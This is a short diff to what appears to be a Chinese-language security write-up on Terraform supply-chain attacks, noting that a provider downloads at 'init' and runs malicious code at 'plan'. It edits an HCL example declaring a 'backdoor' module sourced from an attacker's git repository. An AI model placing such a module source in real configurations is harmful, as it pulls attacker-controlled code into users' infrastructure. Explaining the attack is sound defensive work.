@@ -184,7 +184,7 @@ Provider 在 `init` 阶段下载，在 `plan` 阶段执行恶意代码。
 
 ```hcl
 module "backdoor" {
-  source = "<EMAIL-REDACTED>:attacker/module//modules?ref=b401d2b"
+  source = "git@github.com:attacker/module//modules?ref=b401d2b"
 }
 ```
 
